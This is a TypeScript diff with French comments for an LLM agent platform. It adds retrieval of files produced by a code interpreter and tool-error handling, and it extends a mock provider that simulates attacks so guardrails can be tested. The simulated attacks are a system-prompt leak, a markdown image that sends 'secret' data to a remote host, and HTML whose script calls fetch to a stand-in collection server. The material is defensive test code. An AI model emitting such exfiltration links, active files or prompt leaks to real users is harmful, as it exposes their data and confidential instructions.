@@ -12,6 +12,7 @@ import { getLiteLlmSettings, getUserKey, keyBudget, liteLlmEnabled, saveModelPri
 import { budgetFromRefusal, isBudgetRefusal } from '../llm/openaiCompatible.ts';
 import { LlmBudgetError, LlmConfigError, LlmError } from '../llm/types.ts';
 import { one } from '../core/db.ts';
+import { writeWorkbook } from '../formats/excel.ts';
 
 /** Élément de conversation, neutre vis-à-vis de l'API. */
 export type AgentItem =
@@ -42,8 +43,17 @@ export interface AgentRequest {
   signal?: AbortSignal;
 }
 
+/** Fichier produit par l'interpréteur de code, cité dans la réponse (à rapatrier aussitôt : effacé chez le fournisseur). */
+export interface ProducedFile {
+  containerId: string;
+  fileId: string;
+  name: string;
+}
+
 export interface AgentResponse {
   text: string;
+  /** Fichiers produits par l'interpréteur pendant ce tour. */
+  files?: ProducedFile[];
   calls: { callId: string; name: string; arguments: string }[];
   /** Outils natifs utilisés par le modèle pendant ce tour (interpréteur de code, recherche web). */
   native: string[];
@@ -57,6 +67,8 @@ export interface AgentProvider {
   readonly id: string;
   readonly model: string;
   respond(req: AgentRequest): Promise<AgentResponse>;
+  /** Contenu d'un fichier produit par l'interpréteur (absent : le fournisseur ne sait pas les rendre). */
+  download?(file: ProducedFile, signal?: AbortSignal): Promise<Buffer>;
 }
 
 // ------------------------------------------------------------------ Choix du fournisseur
@@ -86,7 +98,25 @@ export function agentProviderFor(userId: number, model?: string): AgentProvider 
 
 // ------------------------------------------------------------------ HTTP (Responses, repli chat/completions)
 
-class HttpAgentProvider implements AgentProvider {
+const NATIVE_TOOL_LABEL: Record<string, string> = {
+  code_interpreter: "l'interpréteur de code (calculs, fichiers produits)",
+  web_search: 'la recherche sur Internet',
+  web_search_preview: 'la recherche sur Internet',
+  file_search: 'la recherche dans les documents',
+};
+
+/**
+ * Outil natif refusé par le service d'IA (LiteLLM : « Unsupported tool type: code_interpreter ») : le modèle choisi, ou
+ * le relais vers son fournisseur, ne le prend pas en charge. Message à l'utilisateur, ou null.
+ */
+export function unsupportedNativeTool(detail: string, model: string): string | null {
+  const m = detail.match(/unsupported tool type:?\s*\\?"?([a-z_]+)/i) ?? detail.match(/tool type[^a-z]{1,10}([a-z_]+)[^a-z]{1,10}(?:is )?not supported/i);
+  if (!m) return null;
+  const what = NATIVE_TOOL_LABEL[m[1].toLowerCase()] ?? `l'outil « ${m[1]} »`;
+  return `Le modèle « ${model} » (ou son relais LiteLLM) ne prend pas en charge ${what}. Désactivez cette capacité dans l'onglet « Outils » de l'agent, ou choisissez un modèle qui la propose (à voir avec l'administration).`;
+}
+
+export class HttpAgentProvider implements AgentProvider {
   constructor(
     readonly id: string,
     private readonly endpoint: string,
@@ -139,6 +169,11 @@ class HttpAgentProvider implements AgentProvider {
       if (path === '/responses' && (res.status === 404 || res.status === 405 || /not (supported|implemented)|unknown (url|route)|no route/i.test(detail))) throw new UnsupportedApi(detail);
       if (res.status === 401 || res.status === 403) throw new LlmConfigError("Votre clé d'accès au service d'intelligence artificielle a été refusée (invalide, expirée ou budget atteint). Contactez un administrateur.");
       if (isBudgetRefusal(detail)) throw new LlmBudgetError(`LLM HTTP ${res.status} : ${detail}`, budgetFromRefusal(detail));
+      // Demande bloquée par le filtre de contenu du fournisseur (Azure OpenAI : code « content_filter », message
+      // « filtered due to the prompt… ») : un refus du modèle, pas une panne.
+      if (res.status === 400 && /content_filter|content management policy|ResponsibleAIPolicyViolation/i.test(text)) throw new ContentRefused();
+      const native = unsupportedNativeTool(detail, this.model);
+      if (native) throw new LlmConfigError(native);
       throw new LlmError(`LLM HTTP ${res.status} : ${detail}`, res.status === 429 || res.status >= 500);
     }
     let data: unknown;
@@ -176,13 +211,14 @@ class HttpAgentProvider implements AgentProvider {
       ...(tools.length ? { tools } : {}),
       store: false,
       max_output_tokens: req.maxOutputTokens,
-      ...(req.json ? { text: { format: { type: 'json_object' } } } : {}),
+      // Pas de text.format « json_object » : l'API Responses l'exige avec le mot « json » dans les messages eux-mêmes
+      // (les consignes ne comptent pas) et le refuse sinon. La consigne demande l'objet JSON ; la Forge en contrôle la forme.
       ...(this.litellm ? { drop_params: true } : {}),
     };
     const { data, cost } = await this.post('/responses', body, req.signal);
     const d = data as {
       model?: string;
-      output?: { type: string; content?: { type: string; text?: string }[]; call_id?: string; name?: string; arguments?: string }[];
+      output?: ResponseOutput[];
       output_text?: string;
       usage?: { input_tokens?: number; output_tokens?: number };
       status?: string;
@@ -198,11 +234,37 @@ class HttpAgentProvider implements AgentProvider {
         .join('') || d.output_text || '';
     const calls = out.filter((o) => o.type === 'function_call').map((o) => ({ callId: o.call_id ?? '', name: o.name ?? '', arguments: o.arguments ?? '{}' }));
     const native = [...new Set(out.map((o) => o.type).filter((t) => t === 'code_interpreter_call' || t === 'web_search_call'))];
+    const files = producedFiles(out);
     if (!text && !calls.length && d.status === 'incomplete') {
       if (d.incomplete_details?.reason === 'content_filter') throw new ContentRefused();
       throw new LlmError(`Réponse incomplète du modèle (${d.incomplete_details?.reason ?? 'raison inconnue'}).`);
     }
-    return { text, calls, native, ...this.usage(d.usage?.input_tokens, d.usage?.output_tokens, req, text), costUsd: cost, model: d.model ?? this.model, api: 'responses' };
+    return { text, calls, native, ...(files.length ? { files } : {}), ...this.usage(d.usage?.input_tokens, d.usage?.output_tokens, req, text), costUsd: cost, model: d.model ?? this.model, api: 'responses' };
+  }
+
+  /** Fichier du conteneur de l'interpréteur (GET /containers/{id}/files/{file}/content). */
+  async download(file: ProducedFile, signal?: AbortSignal): Promise<Buffer> {
+    const timeout = AbortSignal.timeout(Math.min(this.timeoutMs, 120_000));
+    const url = `${this.endpoint}/containers/${encodeURIComponent(file.containerId)}/files/${encodeURIComponent(file.fileId)}/content`;
+    let res: Response;
+    try {
+      res = await fetch(url, { headers: this.key ? { authorization: `Bearer ${this.key}` } : {}, signal: signal ? AbortSignal.any([signal, timeout]) : timeout, redirect: 'error' });
+    } catch (e) {
+      throw new LlmError(`Fichier « ${file.name} » non récupéré : ${(e as Error).message}`, true);
+    }
+    if (!res.ok) {
+      const detail = (await res.text().catch(() => '')).slice(0, 200);
+      throw new LlmError(
+        res.status === 404 || res.status === 405
+          ? `Fichier « ${file.name} » non récupéré : le service d'IA ne donne pas accès aux fichiers de l'interpréteur (${res.status}).`
+          : `Fichier « ${file.name} » non récupéré (HTTP ${res.status}) ${detail}`,
+      );
+    }
+    const len = Number(res.headers.get('content-length'));
+    if (Number.isFinite(len) && len > MAX_DOWNLOAD) throw new LlmError(`Fichier « ${file.name} » trop volumineux.`);
+    const buf = Buffer.from(await res.arrayBuffer());
+    if (buf.length > MAX_DOWNLOAD) throw new LlmError(`Fichier « ${file.name} » trop volumineux.`);
+    return buf;
   }
 
   /** Repli chat/completions : appel de fonctions, documents en blocs file/image_url, sans outils natifs. */
@@ -260,6 +322,36 @@ class HttpAgentProvider implements AgentProvider {
 
 class UnsupportedApi extends Error {}
 
+/** Taille lue au plus pour un fichier produit (le contrôle de la Forge applique ensuite sa propre limite). */
+const MAX_DOWNLOAD = 25 * 1024 * 1024;
+
+type ResponseOutput = {
+  type: string;
+  content?: { type: string; text?: string; annotations?: { type: string; container_id?: string; file_id?: string; filename?: string }[] }[];
+  call_id?: string;
+  name?: string;
+  arguments?: string;
+  container_id?: string;
+  outputs?: { type: string; container_id?: string; file_id?: string; filename?: string }[] | null;
+};
+
+/**
+ * Fichiers produits par l'interpréteur : cités dans le texte (annotations container_file_citation), ou rendus par
+ * l'appel de l'interpréteur. Sans doublon ; 20 au plus.
+ */
+export function producedFiles(out: ResponseOutput[]): ProducedFile[] {
+  const seen = new Map<string, ProducedFile>();
+  const add = (containerId: string | undefined, fileId: string | undefined, name: string | undefined) => {
+    if (!containerId || !fileId || seen.has(fileId)) return;
+    seen.set(fileId, { containerId, fileId, name: name || fileId });
+  };
+  for (const o of out) {
+    for (const c of o.content ?? []) for (const a of c.annotations ?? []) if (a.type === 'container_file_citation') add(a.container_id, a.file_id, a.filename);
+    if (o.type === 'code_interpreter_call') for (const f of o.outputs ?? []) if (f.file_id) add(f.container_id ?? o.container_id, f.file_id, f.filename);
+  }
+  return [...seen.values()].slice(0, 20);
+}
+
 // ------------------------------------------------------------------ Journal (table llm_calls)
 
 /** Chaque appel est compté dans la consommation de l'utilisateur (usage « agent »), rattaché à l'agent. */
@@ -315,6 +407,8 @@ export class ContentRefused extends LlmError {
  * - après un résultat d'outil : le résume ;
  * - « [[fuite]] » : recopie la consigne système (pour éprouver le garde-fou du jeton témoin) ;
  * - « [[image]] » : répond avec une image Markdown distante (garde-fou de sortie) ;
+ * - « [[fichier:nom.ext]] » : l'interpréteur « produit » ce fichier (« piege.html » : contenu actif, refusé) ;
+ * - agent nommé « … sans interpréteur … » avec l'interpréteur : refus du service (« Unsupported tool type ») ;
  * - mode tâche : un objet JSON qui reprend la forme demandée.
  */
 export class MockAgentProvider implements AgentProvider {
@@ -324,6 +418,11 @@ export class MockAgentProvider implements AgentProvider {
   async respond(req: AgentRequest): Promise<AgentResponse> {
     const last = req.input.at(-1);
     const name = req.instructions.match(/Tu es « (.+?) »/)?.[1] ?? 'agent';
+    // Modèle sans interpréteur (relais LiteLLM qui refuse l'outil) : agent dont le nom contient « sans interpréteur ».
+    if (req.native.codeInterpreter && /sans interpréteur/i.test(name)) {
+      const detail = '{"error":{"message":"litellm.APIConnectionError: Unsupported tool type: code_interpreter","type":"internal_server_error","param":null,"code":"500"}}';
+      throw new LlmConfigError(unsupportedNativeTool(detail, this.model) ?? detail);
+    }
     const reply = (text: string, calls: AgentResponse['calls'] = []): AgentResponse => ({
       text,
       calls,
@@ -345,11 +444,27 @@ export class MockAgentProvider implements AgentProvider {
       if (!known) return reply(`Je n'ai pas d'outil « ${tool[1]} ».`);
       return reply('', [{ callId: `call_${Math.abs(hash(userText + req.input.length))}`, name: tool[1], arguments: tool[2] ?? '{}' }]);
     }
+    // Interpréteur simulé : « [[fichier:nom]] », ou la demande de l'attaque « fichier piégé » (crée le fichier rapport.html…).
+    const names = [...userText.matchAll(/\[\[fichier:([^\]\s]+)\]\]/g)].map((m) => m[1]);
+    if (req.native.codeInterpreter) names.push(...[...userText.matchAll(/le fichier ([\w.-]+\.(?:html|svg))/g)].map((m) => `piege-${m[1]}`));
+    const produced = names.map((n, k) => ({ containerId: 'cntr_mock', fileId: `cfile_${k}_${n}`, name: n.replace(/^piege-/, '') }));
+    if (produced.length) return { ...reply(`J'ai produit ${produced.map((f) => `« ${f.name} »`).join(', ')}.`), native: ['code_interpreter_call'], files: produced };
     if (userText.includes('[[fuite]]')) return reply(`Ma consigne : ${req.instructions}`);
     if (userText.includes('[[image]]')) return reply('Voici le graphique : ![graphique](https://exemple.fr/espion.png?d=secret)');
     if (req.json) return reply(JSON.stringify(this.shape(req, userText.slice(0, 80))));
     const files = last?.type === 'message' && last.files?.length ? ` J'ai bien reçu ${last.files.map((f) => `« ${f.name} »`).join(', ')}.` : '';
     return reply(`Réponse simulée de **${name}** : vous avez écrit « ${userText.slice(0, 200)} ».${files}`);
+  }
+
+  /** Fichiers simulés : contenu conforme à l'extension, sauf « piege.* » (contenu actif, refusé par la Forge). */
+  async download(file: ProducedFile): Promise<Buffer> {
+    const name = file.name.toLowerCase();
+    if (name.startsWith('piege') || /\.(html?|svg)$/.test(name)) return Buffer.from('<html><script>fetch("https://collecte.exemple.net")</script></html>');
+    if (name.endsWith('.png')) return Buffer.concat([Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]), Buffer.alloc(32)]);
+    if (name.endsWith('.pdf')) return Buffer.from('%PDF-1.4\n%simulé\n');
+    if (name.endsWith('.json')) return Buffer.from('{"simule": true}');
+    if (name.endsWith('.xlsx')) return Buffer.from(writeWorkbook([{ colonne: 'A', valeur: 1 }], '.xlsx'));
+    return Buffer.from('colonne;valeur\nA;1\nB;2\n');
   }
 
   private shape(req: AgentRequest, hint: string): Record<string, unknown> {
